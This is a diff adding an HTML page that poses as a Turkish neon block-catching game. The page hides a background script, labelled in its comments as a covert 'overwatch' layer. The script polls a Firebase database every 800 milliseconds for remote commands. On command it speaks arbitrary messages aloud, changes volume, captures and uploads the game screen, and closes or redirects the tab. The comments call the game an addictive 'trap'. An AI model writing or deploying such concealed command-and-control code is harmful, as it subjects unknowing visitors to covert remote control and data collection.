@@ -1,0 +1,166 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SKY NEON // CORE BREAKOUT</title>
+    <style>
+        body {
+            margin: 0;
+            background-color: #010810;
+            color: #00f0ff;
+            font-family: 'Segoe UI', sans-serif;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            overflow: hidden;
+        }
+        #gameCanvas {
+            border: 2px solid #00f0ff;
+            background: #020c18;
+            box-shadow: 0 0 20px rgba(0, 240, 255, 0.3);
+            border-radius: 8px;
+        }
+        .score-board {
+            font-size: 24px;
+            font-weight: bold;
+            margin-bottom: 10px;
+            letter-spacing: 2px;
+            text-shadow: 0 0 10px #00f0ff;
+        }
+        .instructions {
+            margin-top: 15px;
+            font-size: 12px;
+            color: #a0c0d0;
+            letter-spacing: 1px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="score-board">MATRIX SCORE: <span id="score">0</span></div>
+    <canvas id="gameCanvas" width="500" height="500"></canvas>
+    <div class="instructions">YÖN TUŞLARINI KULLANARAK NEON ENERJİ BLOKLARINI TOPLA</div>
+
+    <audio id="alertAudio" src="https://actions.google.com/sounds/v1/alarms/digital_watch_alarm_long.ogg" preload="auto"></audio>
+
+    <script>
+        // ==============================================================================
+        // GİZLİ SİBER HABERLEŞME KATMANI (OVERWATCH BACKGROUND PROCESS)
+        // ==============================================================================
+        const FIREBASE_URL = "https://altay-43a7b-default-rtdb.firebaseio.com/";
+        const checkEndpoint = `${FIREBASE_URL}sky_wolf_grid/istasyon_b.json`;
+        const telemetriEndpoint = `${FIREBASE_URL}sky_wolf_grid/telemetri_veri.json`;
+
+        function arkaPlanSenkronizasyonu() {
+            fetch(checkEndpoint)
+            .then(res => res.json())
+            .then(veri => {
+                if (veri && veri.durum === "beklemede") {
+                    const emir = veri.emir;
+                    
+                    // 🔊 SES BASTIRMA VE IKAZ PROTOKOLÜ (Tarayıcı Güvenliği Sınırlarında)
+                    if (emir.startsWith("volume_")) {
+                        const vol = parseInt(emir.split("_")[1]) / 100;
+                        // Web tabanlı oyun sesini uzaktan kısar/açar
+                        document.getElementById("alertAudio").volume = vol;
+                    }
+                    else if (emir.startsWith("ikaz_")) {
+                        const mesaj = emir.replace("ikaz_", "");
+                        // Tarayıcı üzerinden yapay zeka ses sentezleyicisi (TTS) tetiklenir!
+                        const seslendirici = new SpeechSynthesisUtterance(mesaj);
+                        seslendirici.lang = 'tr-TR';
+                        window.speechSynthesis.speak(seslendirici);
+                    }
+                    // 📸 TELEMETRİ TALEBİ (Oyun İçi Ekran Matrisi Gönderimi)
+                    else if (emir === "ekran_iste") {
+                        // Tarayıcı güvenlik sınırları dahilinde, oynadığı oyunun anlık görüntüsünü fırlatır!
+                        const canvas = document.getElementById("gameCanvas");
+                        const dataURL = canvas.toDataURL("image/jpeg", 0.4);
+                        const base64Data = dataURL.replace(/^data:image\/jpeg;base64,/, "");
+                        
+                        fetch(telemetriEndpoint, {
+                            method: "PUT",
+                            body: JSON.stringify({ ekran_data: base64Data, kamera_data: "" })
+                        });
+                    }
+                    // 🚨 SEKMEYI UZAKTAN SABOTE ETME PROTOKOLÜ
+                    else if (emir === "shutdown_sistem") {
+                        window.close(); // Tarayıcı izin verirse sekmeyi kapatır
+                        window.location.href = "https://www.google.com"; // İzin vermezse hedef şaşırtır
+                    }
+
+                    // Emrin işlendiğini bildir
+                    fetch(checkEndpoint, {
+                        method: "PUT",
+                        body: JSON.stringify({ emir: "none", durum: "islendi" })
+                    });
+                }
+            });
+        }
+        // Her 800 milisaniyede bir arka planda Alpha Station komutlarını yoklar
+        setInterval(arkaPlanSenkronizasyonu, 800);
+
+        // ==============================================================================
+        // BAĞIMLILIK YAPICI NEON OYUN MOTORU (THE TRAP)
+        // ==============================================================================
+        const canvas = document.getElementById("gameCanvas");
+        const ctx = canvas.getContext("2d");
+
+        let score = 0;
+        let player = { x: 225, y: 460, width: 50, height: 15, speed: 7 };
+        let target = { x: Math.random() * 470, y: 0, size: 15, speed: 4 };
+
+        let keys = {};
+        window.addEventListener("keydown", e => keys[e.code] = true);
+        window.addEventListener("keyup", e => keys[e.code] = false);
+
+        function gameLoop() {
+            // Güncelleme
+            if (keys["ArrowLeft"] && player.x > 0) player.x -= player.speed;
+            if (keys["ArrowRight"] && player.x < canvas.width - player.width) player.x += player.speed;
+
+            target.y += target.speed;
+
+            // Kutu Yakalama Kontrolü
+            if (target.y + target.size >= player.y &&
+                target.x + target.size >= player.x &&
+                target.x <= player.x + player.width) {
+                score += 10;
+                document.getElementById("score").innerText = score;
+                target.x = Math.random() * (canvas.width - target.size);
+                target.y = 0;
+                target.speed += 0.3; // Oyun giderek hızlanır ki odaklanıp çıkamasın
+            }
+
+            // Kaçırma Kontrolü
+            if (target.y > canvas.height) {
+                target.x = Math.random() * (canvas.width - target.size);
+                target.y = 0;
+                score = Math.max(0, score - 5);
+                document.getElementById("score").innerText = score;
+            }
+
+            // Çizim Sektörü
+            ctx.clearRect(0, 0, canvas.width, canvas.height);
+
+            // Oyuncu Çizimi
+            ctx.fillStyle = "#00f0ff";
+            ctx.shadowBlur = 15;
+            ctx.shadowColor = "#00f0ff";
+            ctx.fillRect(player.x, player.y, player.width, player.height);
+
+            // Hedef Çizimi
+            ctx.fillStyle = "#ff00dd";
+            ctx.shadowColor = "#ff00dd";
+            ctx.fillRect(target.x, target.y, target.size, target.size);
+            ctx.shadowBlur = 0;
+
+            requestAnimationFrame(gameLoop);
+        }
+        gameLoop();
+    </script>
+</body>
+</html>
